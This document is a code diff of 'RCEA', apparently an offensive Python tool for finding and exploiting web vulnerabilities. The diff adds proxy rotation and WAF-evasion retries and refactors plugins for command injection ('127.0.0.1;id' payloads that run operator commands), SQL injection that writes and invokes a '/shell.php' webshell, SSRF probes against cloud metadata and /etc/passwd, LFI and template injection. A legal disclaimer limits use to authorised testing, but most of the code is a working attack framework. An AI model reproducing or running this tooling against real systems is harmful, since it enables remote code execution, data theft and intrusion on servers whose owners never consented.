@@ -5,9 +5,9 @@ RCEA — Remote Code Execution Anything
 Wolfmask Security Team (WST)
 
 Legal disclaimer:
-  Tool ini hanya untuk pengujian keamanan yang diizinkan (authorized pentest),
-  lab lokal, CTF, dan edukasi. Penggunaan terhadap sistem tanpa izin tertulis
-  adalah ilegal. Penulis tidak bertanggung jawab atas penyalahgunaan.
+  This tool is intended only for authorized security testing (authorized pentest),
+  local labs, CTFs, and education. Use against systems without written permission
+  is illegal. The author is not responsible for misuse.
 """
 
 import argparse
@@ -44,7 +44,7 @@ from rich.syntax import Syntax
 from urllib3.exceptions import InsecureRequestWarning
 requests.packages.urllib3.disable_warnings(InsecureRequestWarning)
 
-VERSION = "2.1.0"
+VERSION = "2.0.0"
 console = Console()
 
 # ============================================================================
@@ -76,6 +76,8 @@ class Config:
     verbose: bool = False
     plugin: Optional[str] = None
     method: str = "GET"
+    method_explicit: bool = False
+    wordlist: Optional[str] = None
     extra_fields: Dict[str, str] = field(default_factory=dict)
     json_body: Optional[str] = None
     content_type: Optional[str] = None
@@ -105,7 +107,7 @@ class Logger:
             try:
                 self.fh = open(path, "a", encoding="utf-8", errors="replace")
             except Exception as e:
-                console.print(f"[red][!] Gagal buka log file: {e}[/red]")
+                console.print(f"[red][!] Failed to open log file: {e}[/red]")
                 self.fh = None
 
     def log(self, level: str, msg: str):
@@ -161,10 +163,44 @@ def throttle():
         time.sleep(1.0 / CONFIG.rate_limit_per_sec)
 
 
+def load_endpoint_wordlist(path: Optional[str]) -> Optional[List[str]]:
+    """Load endpoint wordlist (one endpoint per line), ignoring blank/comments."""
+    if not path:
+        return None
+    try:
+        with open(path, encoding="utf-8") as fh:
+            endpoints: List[str] = []
+            for raw in fh:
+                line = raw.strip()
+                if not line or line.startswith("#"):
+                    continue
+                if not line.startswith("/"):
+                    line = "/" + line
+                endpoints.append(line)
+            return endpoints or None
+    except OSError as e:
+        console.print(f"[red][!] Failed to read wordlist {path}: {e}[/red]")
+        return None
+
+
+def load_targets(path: str) -> List[str]:
+    """Load target URLs, ignoring blank lines and comments (including indented)."""
+    targets: List[str] = []
+    with open(path, encoding="utf-8") as fh:
+        for raw in fh:
+            line = raw.strip()
+            if not line or line.startswith("#"):
+                continue
+            targets.append(line)
+    return targets
+
+
 def build_proxies() -> Optional[Dict[str, str]]:
     p = CONFIG.proxy
     if CONFIG.tor and not p:
         p = "socks5h://127.0.0.1:9050"
+    if not p and CONFIG.proxy_list:
+        p = random.choice(CONFIG.proxy_list)
     if not p:
         return None
     return {"http": p, "https": p}
@@ -214,7 +250,7 @@ class HttpClient:
         else:
             ua = self.UA_POOL[0]
 
-        # urutan header manual (Cloudflare fingerprint urutan)
+        # manual header order (Cloudflare fingerprint ordering)
         self.session.headers.clear()
         self.session.headers.update({
             "User-Agent": ua,
@@ -233,11 +269,10 @@ class HttpClient:
         if CONFIG.cookies:
             self.session.cookies.update(CONFIG.cookies)
 
-    @classmethod
     def _rotate_proxy(self):
-        if not self.proxy_list:
+        if not CONFIG.proxy_list:
             return
-        p = random.choice(self.proxy_list)
+        p = random.choice(CONFIG.proxy_list)
         self.session.proxies = {"http": p, "https": p}
         if CONFIG.verbose:
             console.print(f"[dim]  proxy → {p}[/dim]")
@@ -269,31 +304,34 @@ class HttpClient:
         kw.setdefault("timeout", CONFIG.timeout)
         kw.setdefault("allow_redirects", CONFIG.follow_redirects)
 
-        # jitter / delay
+        # jitter / delay / rate limit
         if CONFIG.evasion == "stealth":
             time.sleep(random.uniform(0.3, 1.5))
-        elif CONFIG.delay > 0:
-            time.sleep(CONFIG.delay)
+        throttle()
 
         if CONFIG.verbose:
             console.print(f"[dim]→ {method} {url} {kw}[/dim]")
 
         last = None
-        for attempt in range(1, CONFIG.max_retries + 1):
+        r = None
+        retries = max(1, int(CONFIG.max_retries))
+        for attempt in range(1, retries + 1):
             try:
                 r = self.session.request(method, url, **kw)
             except requests.RequestException as e:
                 last = e
                 LOG.log("NET", f"{method} {url} attempt {attempt}: {e}")
-                if attempt < CONFIG.max_retries:
+                if attempt < retries:
                     time.sleep(min(2 ** attempt, CONFIG.max_backoff))
                     self._apply_identity()  # rotate UA
+                    if CONFIG.proxy_list:
+                        self._rotate_proxy()
                     continue
                 raise
 
             block = self.is_blocked(r)
             if not block:
-                # sukses — reset adaptive rate
+                # success — reset adaptive rate
                 if CONFIG.adaptive_rate:
                     CONFIG.rate_limit_per_sec = min(
                         CONFIG.rate_limit_per_sec * 1.05,
@@ -301,10 +339,10 @@ class HttpClient:
                     )
                 return r
 
-            # kena block — adaptive turun + backoff
+            # blocked — adaptive slowdown + backoff
             LOG.log("BLOCK", f"{method} {url} attempt {attempt}: {block}")
             if CONFIG.verbose:
-                console.print(f"[yellow]⚠ WAF block: {block} (attempt {attempt}/{CONFIG.max_retries})[/yellow]")
+                console.print(f"[yellow]⚠ WAF block: {block} (attempt {attempt}/{retries})[/yellow]")
 
             if CONFIG.adaptive_rate:
                 CONFIG.rate_limit_per_sec = max(
@@ -319,21 +357,27 @@ class HttpClient:
             except (ValueError, TypeError):
                 pass
 
-            if attempt < CONFIG.max_retries:
-                sleep_s = retry_after if retry_after > 0 else min(2 ** attempt, CONFIG.max_backoff)
+            if attempt < retries:
+                if retry_after > 0:
+                    sleep_s = min(retry_after, CONFIG.max_backoff)
+                else:
+                    sleep_s = min(2 ** attempt, CONFIG.max_backoff)
+                sleep_s = max(0.0, sleep_s)
                 if CONFIG.verbose:
                     console.print(f"[dim]  sleeping {sleep_s:.1f}s...[/dim]")
                 time.sleep(sleep_s)
                 self._apply_identity()  # rotate UA + header
-                # kalau ada proxy rotasi
-                if CONFIG.proxy_file:
+                # rotate proxy if configured
+                if CONFIG.proxy_list:
                     self._rotate_proxy()
                 continue
             return r  # exhausted — return last response
 
         if last:
             raise last
-        return r
+        if r is not None:
+            return r
+        raise requests.RequestException(f"request failed after {retries} retries")
 
 # ============================================================================
 # PAYLOAD LIBRARY
@@ -551,28 +595,57 @@ class Verifier:
 
     def time_based(self, url: str, method: str, payload_key: str, payload_val: str,
                    delay_cmd: str = "sleep 5", **kw) -> bool:
-        """Return True if response delayed ~5s vs baseline."""
+        """Return True if response delayed ~5s vs baseline (respects request config)."""
+        method = (method or "GET").upper()
+        headers = dict(kw.pop("headers", {}) or {})
+        if CONFIG.content_type:
+            headers["Content-Type"] = CONFIG.content_type
+        extras = dict(CONFIG.extra_fields)
+        base_kw = dict(kw)
+        test_kw = dict(kw)
+
+        if method == "GET":
+            base_params = dict(base_kw.get("params") or {})
+            base_params.update(extras)
+            test_params = dict(base_params)
+            test_params[payload_key] = payload_val
+            base_kw["params"] = base_params
+            test_kw["params"] = test_params
+        elif CONFIG.json_body:
+            try:
+                base_body = json.loads(CONFIG.json_body)
+            except json.JSONDecodeError:
+                base_body = {}
+            if not isinstance(base_body, dict):
+                base_body = {}
+            test_body = dict(base_body)
+            test_body[payload_key] = payload_val
+            base_kw["json"] = base_body
+            test_kw["json"] = test_body
+            headers.setdefault("Content-Type", "application/json")
+        else:
+            base_data = dict(base_kw.get("data") or {})
+            base_data.update(extras)
+            test_data = dict(base_data)
+            test_data[payload_key] = payload_val
+            base_kw["data"] = base_data
+            test_kw["data"] = test_data
+
+        if headers:
+            base_kw["headers"] = headers
+            test_kw["headers"] = dict(headers)
+
         try:
-            t0 = time.time()
-            self.http.request(method, url, **kw)
-            t_base = time.time() - t0
+            t0 = time.monotonic()
+            self.http.request(method, url, **base_kw)
+            t_base = time.monotonic() - t0
         except requests.RequestException:
             return False
 
-        kw2 = dict(kw)
-        if method == "GET":
-            kw2.setdefault("params", {})
-            kw2["params"] = dict(kw2["params"])
-            kw2["params"][payload_key] = payload_val
-        else:
-            kw2.setdefault("data", {})
-            kw2["data"] = dict(kw2["data"])
-            kw2["data"][payload_key] = payload_val
-
         try:
-            t0 = time.time()
-            self.http.request(method, url, **kw2)
-            t_test = time.time() - t0
+            t0 = time.monotonic()
+            self.http.request(method, url, **test_kw)
+            t_test = time.monotonic() - t0
         except requests.RequestException:
             return False
 
@@ -604,6 +677,50 @@ class Finding:
     timestamp: str = field(default_factory=lambda: datetime.now(timezone.utc).isoformat())
 
 
+def _is_sensitive_key(name: str) -> bool:
+    low = name.lower()
+    return any(tok in low for tok in (
+        "auth", "cookie", "token", "secret", "password", "passwd", "key", "session"
+    ))
+
+
+def _redact_url(url: Optional[str]) -> Optional[str]:
+    if not url:
+        return url
+    try:
+        p = urllib.parse.urlsplit(url)
+        if p.username is None and p.password is None:
+            return url
+        host = p.hostname or ""
+        if p.port:
+            host = f"{host}:{p.port}"
+        netloc = f"***@{host}"
+        return urllib.parse.urlunsplit((p.scheme, netloc, p.path, p.query, p.fragment))
+    except Exception:
+        return "***"
+
+
+def _redacted_config() -> Dict[str, Any]:
+    cfg = asdict(CONFIG)
+    if cfg.get("cookies"):
+        cfg["cookies"] = {k: "***" for k in cfg["cookies"]}
+    if cfg.get("custom_headers"):
+        cfg["custom_headers"] = {
+            k: ("***" if _is_sensitive_key(k) else v)
+            for k, v in cfg["custom_headers"].items()
+        }
+    if cfg.get("extra_fields"):
+        cfg["extra_fields"] = {
+            k: ("***" if _is_sensitive_key(k) else v)
+            for k, v in cfg["extra_fields"].items()
+        }
+    if cfg.get("proxy"):
+        cfg["proxy"] = _redact_url(cfg["proxy"])
+    if cfg.get("proxy_list"):
+        cfg["proxy_list"] = [_redact_url(p) for p in cfg["proxy_list"]]
+    return cfg
+
+
 class Reporter:
     def __init__(self):
         self.findings: List[Finding] = []
@@ -617,8 +734,8 @@ class Reporter:
     def to_json(self, path: str):
         data = {
             "version": VERSION,
-            "timestamp": datetime.utcnow().isoformat(),
-            "config": asdict(CONFIG),
+            "timestamp": datetime.now(timezone.utc).isoformat(),
+            "config": _redacted_config(),
             "findings": [asdict(f) for f in self.findings],
         }
         with open(path, "w", encoding="utf-8") as fh:
@@ -682,59 +799,90 @@ REPORTER = Reporter()
 class StateDB:
     def __init__(self, path: str):
         self.path = path
+        self.lock = threading.RLock()
         self.conn = sqlite3.connect(path, check_same_thread=False)
         self._init()
 
     def _init(self):
-        cur = self.conn.cursor()
-        cur.execute("""
-            CREATE TABLE IF NOT EXISTS scans (
-                id INTEGER PRIMARY KEY AUTOINCREMENT,
-                target TEXT, endpoint TEXT, vector TEXT,
-                param TEXT, payload TEXT, evidence TEXT,
-                severity TEXT, timestamp TEXT, done INTEGER DEFAULT 1
-            )
-        """)
-        cur.execute("""
-            CREATE TABLE IF NOT EXISTS queue (
-                id INTEGER PRIMARY KEY AUTOINCREMENT,
-                target TEXT, endpoint TEXT, param TEXT, vector TEXT, done INTEGER DEFAULT 0
-            )
-        """)
-        self.conn.commit()
+        with self.lock:
+            cur = self.conn.cursor()
+            cur.execute("""
+                CREATE TABLE IF NOT EXISTS scans (
+                    id INTEGER PRIMARY KEY AUTOINCREMENT,
+                    target TEXT, endpoint TEXT, vector TEXT,
+                    param TEXT, payload TEXT, evidence TEXT,
+                    severity TEXT, timestamp TEXT, done INTEGER DEFAULT 1
+                )
+            """)
+            cur.execute("""
+                CREATE TABLE IF NOT EXISTS queue (
+                    id INTEGER PRIMARY KEY AUTOINCREMENT,
+                    target TEXT, endpoint TEXT, param TEXT, vector TEXT, done INTEGER DEFAULT 0
+                )
+            """)
+            self.conn.commit()
 
     def add_finding(self, f: Finding):
-        cur = self.conn.cursor()
-        cur.execute(
-            "INSERT INTO scans (target,endpoint,vector,param,payload,evidence,severity,timestamp) "
-            "VALUES (?,?,?,?,?,?,?,?)",
-            (f.target, f.endpoint, f.vector, f.param, f.payload, f.evidence, f.severity, f.timestamp)
-        )
-        self.conn.commit()
+        with self.lock:
+            cur = self.conn.cursor()
+            cur.execute(
+                "INSERT INTO scans (target,endpoint,vector,param,payload,evidence,severity,timestamp) "
+                "VALUES (?,?,?,?,?,?,?,?)",
+                (f.target, f.endpoint, f.vector, f.param, f.payload, f.evidence, f.severity, f.timestamp)
+            )
+            self.conn.commit()
+
+    def load_findings(self) -> List[Finding]:
+        with self.lock:
+            cur = self.conn.cursor()
+            cur.execute(
+                "SELECT target,endpoint,vector,param,payload,evidence,severity,timestamp "
+                "FROM scans ORDER BY id"
+            )
+            findings = []
+            for row in cur.fetchall():
+                findings.append(Finding(
+                    target=row[0], endpoint=row[1], vector=row[2], param=row[3],
+                    payload=row[4], evidence=row[5], severity=row[6], timestamp=row[7],
+                ))
+            return findings
 
     def add_queue(self, target: str, endpoint: str, param: str, vector: str):
-        cur = self.conn.cursor()
-        cur.execute(
-            "INSERT INTO queue (target,endpoint,param,vector) VALUES (?,?,?,?)",
-            (target, endpoint, param, vector)
-        )
-        self.conn.commit()
+        with self.lock:
+            cur = self.conn.cursor()
+            cur.execute(
+                "SELECT id FROM queue WHERE target=? AND endpoint=? AND param=? "
+                "AND vector=? AND done=0",
+                (target, endpoint, param, vector)
+            )
+            row = cur.fetchone()
+            if row:
+                return row[0]
+            cur.execute(
+                "INSERT INTO queue (target,endpoint,param,vector) VALUES (?,?,?,?)",
+                (target, endpoint, param, vector)
+            )
+            self.conn.commit()
+            return cur.lastrowid
 
     def pop_queue(self):
-        cur = self.conn.cursor()
-        cur.execute("SELECT id,target,endpoint,param,vector FROM queue WHERE done=0 ORDER BY id LIMIT 1")
-        row = cur.fetchone()
-        if not row:
-            return None
-        return {"id": row[0], "target": row[1], "endpoint": row[2], "param": row[3], "vector": row[4]}
+        with self.lock:
+            cur = self.conn.cursor()
+            cur.execute("SELECT id,target,endpoint,param,vector FROM queue WHERE done=0 ORDER BY id LIMIT 1")
+            row = cur.fetchone()
+            if not row:
+                return None
+            return {"id": row[0], "target": row[1], "endpoint": row[2], "param": row[3], "vector": row[4]}
 
     def mark_done(self, qid: int):
-        cur = self.conn.cursor()
-        cur.execute("UPDATE queue SET done=1 WHERE id=?", (qid,))
-        self.conn.commit()
+        with self.lock:
+            cur = self.conn.cursor()
+            cur.execute("UPDATE queue SET done=1 WHERE id=?", (qid,))
+            self.conn.commit()
 
     def close(self):
-        self.conn.close()
+        with self.lock:
+            self.conn.close()
 
 
 STATE_DB: Optional[StateDB] = None
@@ -747,58 +895,86 @@ STATE_DB: Optional[StateDB] = None
 class BasePlugin:
     name = "base"
     vector = "base"
-    wordlist: Optional[str] = None
+    ENDPOINTS: List[str] = []
+    PARAMS: List[str] = []
 
-    def __init__(self, http: HttpClient, verifier: Verifier):
+    def __init__(self, http: HttpClient, verifier: Verifier,
+                 endpoints: Optional[List[str]] = None,
+                 params: Optional[List[str]] = None):
         self.http = http
         self.verifier = verifier
+        self.endpoints = list(endpoints) if endpoints else list(self.ENDPOINTS)
+        self.params = list(params) if params else list(self.PARAMS)
+        self._restricted = endpoints is not None or params is not None
 
     def detect(self, target: str) -> List[Finding]:
         raise NotImplementedError
 
+    def detect_url(self, url: str, param: str = "host") -> List[Finding]:
+        """Generic single-endpoint scan: reuse plugin detect for exact URL+param."""
+        old_endpoints, old_params, old_restricted = (
+            self.endpoints, self.params, self._restricted
+        )
+        self.endpoints = [""]
+        self.params = [param]
+        self._restricted = True
+        try:
+            return self.detect(url)
+        finally:
+            self.endpoints, self.params, self._restricted = (
+                old_endpoints, old_params, old_restricted
+            )
+
     def exploit(self, finding: Finding, cmd: str) -> str:
         raise NotImplementedError
 
-    def _send(self, url: str, param: str, payload: str,
-              extra_headers: Optional[Dict[str, str]] = None,
-              extra_params: Optional[Dict[str, str]] = None) -> requests.Response:
-        """Send payload via configured method (GET/POST/PUT/PATCH/DELETE)."""
+    def _build_request(self, param: str, payload: str,
+                       extra_headers: Optional[Dict[str, str]] = None,
+                       extra_params: Optional[Dict[str, str]] = None,
+                       method: Optional[str] = None) -> Tuple[str, Dict[str, Any]]:
         headers = dict(extra_headers or {})
         if CONFIG.content_type:
             headers["Content-Type"] = CONFIG.content_type
 
-        method = CONFIG.method.upper()
+        req_method = (method or CONFIG.method or "GET").upper()
         extras = dict(CONFIG.extra_fields)
         if extra_params:
             extras.update(extra_params)
 
-        if method == "GET":
-            params = {param: payload, **extras}
-            return self.http.request("GET", url, params=params, headers=headers)
+        if req_method == "GET":
+            params = dict(extras)
+            params[param] = payload
+            return req_method, {"params": params, "headers": headers}
 
-        # POST / PUT / PATCH / DELETE
         if CONFIG.json_body:
             try:
                 body = json.loads(CONFIG.json_body)
             except json.JSONDecodeError:
                 body = {}
+            if not isinstance(body, dict):
+                body = {}
+            if extra_params:
+                body.update(extra_params)
             body[param] = payload
             headers.setdefault("Content-Type", "application/json")
-            return self.http.request(method, url, json=body, headers=headers)
+            return req_method, {"json": body, "headers": headers}
 
-        # form-urlencoded mode
-        data = {param: payload, **extras}
-        return self.http.request(method, url, data=data, headers=headers)
+        data = dict(extras)
+        data[param] = payload
+        return req_method, {"data": data, "headers": headers}
 
-    def _get_endpoints(self) -> List[str]:
-        """Return endpoints — dari self.wordlist kalau di-set, else plugin ENDPOINTS."""
-        if self.wordlist:
-            try:
-                with open(self.wordlist, encoding="utf-8") as f:
-                    return [l.strip() for l in f if l.strip() and not l.startswith("#")]
-            except Exception as e:
-                LOG.log("ERROR", f"wordlist {self.wordlist}: {e}")
-        return getattr(self, "ENDPOINTS", [])
+    def _send(self, url: str, param: str, payload: str,
+              extra_headers: Optional[Dict[str, str]] = None,
+              extra_params: Optional[Dict[str, str]] = None,
+              method: Optional[str] = None) -> requests.Response:
+        """Send payload via configured method (GET/POST/PUT/PATCH/DELETE)."""
+        req_method, kwargs = self._build_request(
+            param, payload,
+            extra_headers=extra_headers,
+            extra_params=extra_params,
+            method=method,
+        )
+        return self.http.request(req_method, url, **kwargs)
         
 # ============================================================================
 # PLUGIN: CMD INJECTION (GET / POST / HEADER / COOKIE)
@@ -820,9 +996,11 @@ class CmdInjectionPlugin(BasePlugin):
     def detect(self, target: str) -> List[Finding]:
         findings = []
         base = target.rstrip("/")
-        for ep in self._get_endpoints():
+        method = (CONFIG.method or "GET").upper()
+        vector = f"cmd_ping_{method.lower()}"
+        for ep in self.endpoints:
             url = base + ep
-            for param in self.PARAMS:
+            for param in self.params:
                 try:
                     r = self._send(url, param, "127.0.0.1;id")
                     if HttpClient.is_blocked(r):
@@ -831,23 +1009,25 @@ class CmdInjectionPlugin(BasePlugin):
                     if "uid=" in txt and "gid=" in txt:
                         findings.append(Finding(
                             target=target, endpoint=url,
-                            vector="cmd_ping_get", param=param,
+                            vector=vector, param=param,
                             payload="127.0.0.1;id", evidence=txt[:300],
                         ))
                         continue
-                    if self.verifier.time_based(url, "GET", param, "127.0.0.1;sleep 5"):
+                    if self.verifier.time_based(url, method, param, "127.0.0.1;sleep 5"):
                         findings.append(Finding(
                             target=target, endpoint=url,
-                            vector="cmd_ping_get_blind", param=param,
+                            vector=f"{vector}_blind", param=param,
                             payload="127.0.0.1;sleep 5", evidence="time-based",
                         ))
                 except requests.RequestException:
                     pass
         return findings
-      
+
     def detect_url(self, url: str, param: str = "host") -> List[Finding]:
-        """Scan satu URL spesifik — pakai --method + --param dari CLI."""
+        """Scan a specific URL — uses --method + --param from the CLI."""
         findings = []
+        method = (CONFIG.method or "GET").upper()
+        vector = f"cmd_ping_{method.lower()}"
         try:
             r = self._send(url, param, "127.0.0.1;id")
             if HttpClient.is_blocked(r):
@@ -856,8 +1036,15 @@ class CmdInjectionPlugin(BasePlugin):
             if "uid=" in txt and "gid=" in txt:
                 findings.append(Finding(
                     target=url, endpoint=url,
-                    vector="cmd_ping_get", param=param,
+                    vector=vector, param=param,
                     payload="127.0.0.1;id", evidence=txt[:300],
+                ))
+                return findings
+            if self.verifier.time_based(url, method, param, "127.0.0.1;sleep 5"):
+                findings.append(Finding(
+                    target=url, endpoint=url,
+                    vector=f"{vector}_blind", param=param,
+                    payload="127.0.0.1;sleep 5", evidence="time-based",
                 ))
         except requests.RequestException:
             pass
@@ -866,13 +1053,6 @@ class CmdInjectionPlugin(BasePlugin):
     def exploit(self, finding: Finding, cmd: str) -> str:
         cmd = Payloads.evade(cmd, CONFIG.evasion)
         try:
-            if finding.vector in ("cmd_ping_get", "cmd_ping_post", "cmd_ping_put", "cmd_ping_patch", "cmd_ping_delete"):
-                r = self._send(finding.endpoint, finding.param, f"127.0.0.1;{cmd}")
-                return self._strip_html(r.text)
-            if finding.vector == "cmd_ping_post":
-                r = self.http.request("POST", finding.endpoint,
-                                      data={finding.param: f"127.0.0.1;{cmd}"})
-                return self._strip_html(r.text)
             if finding.vector == "cmd_ping_json":
                 r = self.http.request("POST", finding.endpoint,
                                       json={"cmd": cmd, "host": f"127.0.0.1;{cmd}"})
@@ -880,6 +1060,9 @@ class CmdInjectionPlugin(BasePlugin):
             if finding.vector == "cmd_ping_header":
                 r = self.http.request("GET", finding.endpoint,
                                       headers={finding.param: f"127.0.0.1;{cmd}"})
+                return self._strip_html(r.text)
+            if finding.vector.startswith("cmd_ping_") and not finding.vector.endswith("_blind"):
+                r = self._send(finding.endpoint, finding.param, f"127.0.0.1;{cmd}")
                 return self._strip_html(r.text)
         except requests.RequestException as e:
             return f"[err] {e}"
@@ -905,9 +1088,9 @@ class EvalPlugin(BasePlugin):
     def detect(self, target: str) -> List[Finding]:
         findings = []
         base = target.rstrip("/")
-        for ep in self._get_endpoints():
+        for ep in self.endpoints:
             url = base + ep
-            for param in self.PARAMS:
+            for param in self.params:
                 try:
                     r = self._send(url, param, "1+1")
                     if HttpClient.is_blocked(r):
@@ -921,22 +1104,6 @@ class EvalPlugin(BasePlugin):
                         ))
                 except requests.RequestException:
                     pass
-        return findings
-    def detect_url(self, url: str, param: str = "expr") -> List[Finding]:
-        findings = []
-        try:
-            r = self._send(url, param, "1+1")
-            if HttpClient.is_blocked(r):
-                return findings
-            txt = self._strip_html(r.text)
-            if re.fullmatch(r"\s*2\s*", txt):
-                findings.append(Finding(
-                    target=url, endpoint=url,
-                    vector="eval_get", param=param,
-                    payload="1+1", evidence=txt[:200],
-                ))
-        except requests.RequestException:
-            pass
         return findings
 
     def exploit(self, finding: Finding, cmd: str) -> str:
@@ -972,14 +1139,14 @@ class SSTIPlugin(BasePlugin):
     def detect(self, target: str) -> List[Finding]:
         findings = []
         base = target.rstrip("/")
-        for ep in self._get_endpoints():
+        for ep in self.endpoints:
             url = base + ep
-            for param in self.PARAMS:
+            for param in self.params:
                 for engine, probe in Payloads.SSTI.items():
                     try:
                         r = self._send(url, param, probe["probe"])
                         if HttpClient.is_blocked(r):
-                           continue
+                            continue
                         txt = self._strip_html(r.text)
                         if probe["expect"] in txt.split()[:5]:
                             findings.append(Finding(
@@ -990,25 +1157,6 @@ class SSTIPlugin(BasePlugin):
                             break
                     except requests.RequestException:
                         pass
-        return findings
-      
-    def detect_url(self, url: str, param: str = "name") -> List[Finding]:
-        findings = []
-        for engine, probe in Payloads.SSTI.items():
-            try:
-                r = self._send(url, param, probe["probe"])
-                if HttpClient.is_blocked(r):
-                    continue
-                txt = self._strip_html(r.text)
-                if probe["expect"] in txt.split()[:5]:
-                    findings.append(Finding(
-                        target=url, endpoint=url,
-                        vector=f"ssti_{engine}", param=param,
-                        payload=probe["probe"], evidence=txt[:200],
-                    ))
-                    break
-            except requests.RequestException:
-                pass
         return findings
 
     def exploit(self, finding: Finding, cmd: str) -> str:
@@ -1042,14 +1190,14 @@ class LFIPlugin(BasePlugin):
     def detect(self, target: str) -> List[Finding]:
         findings = []
         base = target.rstrip("/")
-        for ep in self._get_endpoints():
+        for ep in self.endpoints:
             url = base + ep
-            for param in self.PARAMS:
+            for param in self.params:
                 for payload in Payloads.LFI["linux"]:
                     try:
                         r = self._send(url, param, payload)
                         if HttpClient.is_blocked(r):
-                           continue
+                            continue
                         txt = self._strip_html(r.text)
                         if any(m in txt for m in Payloads.LFI["markers"]):
                             findings.append(Finding(
@@ -1060,25 +1208,6 @@ class LFIPlugin(BasePlugin):
                             break
                     except requests.RequestException:
                         pass
-        return findings
-
-    def detect_url(self, url: str, param: str = "file") -> List[Finding]:
-        findings = []
-        for payload in Payloads.LFI["linux"]:
-            try:
-                r = self._send(url, param, payload)
-                if HttpClient.is_blocked(r):
-                    continue
-                txt = self._strip_html(r.text)
-                if any(m in txt for m in Payloads.LFI["markers"]):
-                    findings.append(Finding(
-                        target=url, endpoint=url,
-                        vector="lfi", param=param,
-                        payload=payload, evidence=txt[:300],
-                    ))
-                    break
-            except requests.RequestException:
-                pass
         return findings
 
     def exploit(self, finding: Finding, cmd: str) -> str:
@@ -1117,9 +1246,9 @@ class SQLiPlugin(BasePlugin):
     def detect(self, target: str) -> List[Finding]:
         findings = []
         base = target.rstrip("/")
-        for ep in self._get_endpoints():
+        for ep in self.endpoints:
             url = base + ep
-            for param in self.PARAMS:
+            for param in self.params:
                 for db, data in Payloads.SQLI.items():
                     try:
                         r_true = self._send(url, param, data["probe"])
@@ -1139,27 +1268,6 @@ class SQLiPlugin(BasePlugin):
                         pass
         return findings
 
-    def detect_url(self, url: str, param: str = "id") -> List[Finding]:
-        findings = []
-        for db, data in Payloads.SQLI.items():
-            try:
-                r_true = self._send(url, param, data["probe"])
-                r_false = self._send(url, param, data["probe_false"])
-                if HttpClient.is_blocked(r_true) or HttpClient.is_blocked(r_false):
-                    continue
-                t_true = self._strip_html(r_true.text)
-                t_false = self._strip_html(r_false.text)
-                if t_true != t_false and len(t_true) != len(t_false):
-                    findings.append(Finding(
-                        target=url, endpoint=url,
-                        vector=f"sqli_{db}", param=param,
-                        payload=data["probe"], evidence=t_true[:300],
-                    ))
-                    break
-            except requests.RequestException:
-                pass
-        return findings
-
     def exploit(self, finding: Finding, cmd: str) -> str:
         db = finding.vector.replace("sqli_", "")
         data = Payloads.SQLI.get(db, {})
@@ -1168,6 +1276,21 @@ class SQLiPlugin(BasePlugin):
             return "[sqli: no rce payload]"
         try:
             r = self._send(finding.endpoint, finding.param, payload)
+            if db == "mysql":
+                # The MySQL payload writes a small webshell; invoke it with cmd.
+                parts = urllib.parse.urlsplit(finding.endpoint)
+                if parts.scheme and parts.netloc:
+                    shell_url = urllib.parse.urlunsplit(
+                        (parts.scheme, parts.netloc, "/shell.php", "", "")
+                    )
+                    try:
+                        sh = self.http.request("GET", shell_url, params={"c": cmd})
+                        if not HttpClient.is_blocked(sh) and sh.text:
+                            txt = self._strip_html(sh.text)
+                            if txt:
+                                return txt
+                    except requests.RequestException:
+                        pass
             return self._strip_html(r.text)
         except requests.RequestException as e:
             return f"[err] {e}"
@@ -1186,7 +1309,7 @@ class SSRFPlugin(BasePlugin):
     ]
     PARAMS = ["url", "uri", "path", "dest", "target", "endpoint", "link", "src"]
 
-    # internal targets yang menarik
+    # interesting internal targets
     INTERNAL_PROBES = [
         ("http://127.0.0.1/", "loopback"),
         ("http://localhost/", "localhost"),
@@ -1208,19 +1331,20 @@ class SSRFPlugin(BasePlugin):
         findings = []
         base = target.rstrip("/")
 
-        for ep in self._get_endpoints():
+        for ep in self.endpoints:
             url = base + ep
-            for param in self.PARAMS:
-                # 1) OOB via CONFIG.oob_host kalau ada
+            for param in self.params:
+                # 1) OOB via CONFIG.oob_host if configured
                 if CONFIG.oob_host:
                     marker = f"rcea-{rand_str(6)}"
                     oob_url = f"http://{CONFIG.oob_host}/{marker}"
                     try:
                         r = self._send(url, param, oob_url)
                         if HttpClient.is_blocked(r):
-                           continue
+                            continue
                         txt = self._strip_html(r.text)
-                        if marker in txt or (r.status_code == 200 and txt and "not found" not in txt.lower()):
+                        # Only trust an in-band marker that is not a raw URL reflection.
+                        if marker in txt and oob_url not in txt:
                             findings.append(Finding(
                                 target=target, endpoint=url,
                                 vector="ssrf_oob", param=param,
@@ -1236,7 +1360,7 @@ class SSRFPlugin(BasePlugin):
                         r = self._send(url, param, probe)
                         txt = self._strip_html(r.text)
                         low = txt.lower()
-                        # tanda-tanda sukses SSRF
+                        # SSRF success indicators
                         if label == "file_passwd" and "root:" in txt:
                             findings.append(Finding(
                                 target=target, endpoint=url,
@@ -1247,7 +1371,7 @@ class SSRFPlugin(BasePlugin):
                             break
                         if label in ("aws_metadata", "gcp_metadata") and (
                             "ami-id" in low or "instance-id" in low
-                            or "computeMetadata" in low or "project" in low
+                            or "computemetadata" in low or "project" in low
                         ):
                             findings.append(Finding(
                                 target=target, endpoint=url,
@@ -1263,7 +1387,7 @@ class SSRFPlugin(BasePlugin):
                                 payload=probe, evidence=txt[:300],
                             ))
                             break
-                        # loopback / localhost — cek diff vs baseline
+                        # loopback / localhost — check diff vs baseline
                         if label in ("loopback", "localhost", "ipv6_loopback") and \
                            r.status_code == 200 and len(txt) > 20 and \
                            "not found" not in low and "error" not in low[:40]:
@@ -1278,52 +1402,8 @@ class SSRFPlugin(BasePlugin):
 
         return findings
 
-    def detect_url(self, url: str, param: str = "url") -> List[Finding]:
-        findings = []
-        if CONFIG.oob_host:
-            marker = f"rcea-{rand_str(6)}"
-            oob_url = f"http://{CONFIG.oob_host}/{marker}"
-            try:
-                r = self._send(url, param, oob_url)
-                txt = self._strip_html(r.text)
-                if marker in txt or (r.status_code == 200 and txt and "not found" not in txt.lower()):
-                    findings.append(Finding(
-                        target=url, endpoint=url,
-                        vector="ssrf_oob", param=param,
-                        payload=oob_url, evidence=txt[:300],
-                    ))
-                    return findings
-            except requests.RequestException:
-                pass
-        for probe, label in self.INTERNAL_PROBES:
-            try:
-                r = self._send(url, param, probe)
-                txt = self._strip_html(r.text)
-                low = txt.lower()
-                if label == "file_passwd" and "root:" in txt:
-                    findings.append(Finding(
-                        target=url, endpoint=url,
-                        vector="ssrf_file", param=param,
-                        payload=probe, evidence=txt[:300],
-                        severity="critical",
-                    ))
-                    break
-                if label in ("aws_metadata", "gcp_metadata") and (
-                    "ami-id" in low or "instance-id" in low or "computeMetadata" in low
-                ):
-                    findings.append(Finding(
